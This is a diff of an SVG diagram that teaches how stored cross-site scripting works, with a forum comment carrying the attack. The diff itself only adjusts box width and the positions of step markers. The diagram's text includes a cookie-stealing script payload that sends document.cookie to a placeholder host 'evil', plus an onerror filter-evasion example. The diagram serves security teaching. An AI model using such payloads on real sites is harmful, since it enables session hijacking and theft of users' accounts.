@@ -68,7 +68,7 @@
 <rect width="1100" height="520" fill="#ffffff"/>
 <text x="550.0" y="30.0" font-family="Helvetica, Arial, sans-serif" font-size="19" fill="#1f2933" font-weight="bold" text-anchor="middle">Stored XSS: one malicious comment runs in every visitor&#x27;s browser</text>
 <use href="#i-attacker" x="50.0" y="110.0" width="80" height="80"/><text x="90.0" y="205.0" font-family="Helvetica, Arial, sans-serif" font-size="15" fill="#1f2933" font-weight="bold" text-anchor="middle">Attacker</text>
-<g class="st s1"><rect x="150.0" y="60.0" width="330.0" height="40.0" rx="6" fill="#1f2933" fill-opacity="1" stroke="#1f2933" stroke-width="1"/></g>
+<g class="st s1"><rect x="150.0" y="60.0" width="366.0" height="40.0" rx="6" fill="#1f2933" fill-opacity="1" stroke="#1f2933" stroke-width="1"/></g>
 <g class="st s1"><text x="315.0" y="86.0" font-family="Helvetica, Arial, sans-serif" font-size="11" fill="#8fd16a" font-weight="bold" text-anchor="middle">&lt;script&gt;fetch(&#x27;//evil/?c=&#x27;+document.cookie)&lt;/script&gt;</text></g>
 <g class="st s1"><path d="M140.0 150.0 L440.0 150.0" fill="none" stroke="#c0392b" stroke-width="2.6" marker-end="url(#a-c0392b)" stroke-linejoin="round"/><text data-al="0" x="290.0" y="142.0" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#c0392b" font-weight="bold" text-anchor="middle" stroke="#ffffff" stroke-width="5" stroke-linejoin="round" paint-order="stroke">POST comment</text></g>
 <g class="st s2"><use href="#i-server" x="460.0" y="110.0" width="80" height="80"/><text x="500.0" y="205.0" font-family="Helvetica, Arial, sans-serif" font-size="15" fill="#1f2933" font-weight="bold" text-anchor="middle">Forum</text></g>
@@ -94,8 +94,8 @@
 <g class="st s5"><text x="60.0" y="446.0" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#1f2933" font-weight="bold" text-anchor="start">+  HttpOnly cookies cannot be read by script</text></g>
 <g class="st s5"><text x="60.0" y="472.0" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#c0392b" font-weight="normal" text-anchor="start">x  Blacklist filters fail: &lt;img src=x onerror=...&gt; slips past</text></g>
 <g class="st s1"><circle cx="150" cy="120" r="12" fill="#c0392b" stroke="#fff" stroke-width="2"/><text x="150.0" y="124.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">1</text></g>
-<g class="st s2"><circle cx="470" cy="96" r="12" fill="#c0392b" stroke="#fff" stroke-width="2"/><text x="470.0" y="100.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">2</text></g>
+<g class="st s2"><circle cx="499.0" cy="77.0" r="12" fill="#c0392b" stroke="#fff" stroke-width="2"/><text x="499.0" y="81.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">2</text></g>
 <g class="st s3"><circle cx="564.0" cy="250.0" r="12" fill="#d9822b" stroke="#fff" stroke-width="2"/><text x="564.0" y="254.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">3</text></g>
 <g class="st s4"><circle cx="1000" cy="270" r="12" fill="#c0392b" stroke="#fff" stroke-width="2"/><text x="1000.0" y="274.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">4</text></g>
-<g class="st s5"><circle cx="40" cy="310" r="12" fill="#2e7d32" stroke="#fff" stroke-width="2"/><text x="40.0" y="314.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">5</text></g>
+<g class="st s5"><circle cx="563.0" cy="327.0" r="12" fill="#2e7d32" stroke="#fff" stroke-width="2"/><text x="563.0" y="331.6" font-family="Helvetica, Arial, sans-serif" font-size="13" fill="#fff" font-weight="bold" text-anchor="middle">5</text></g>
 </svg>
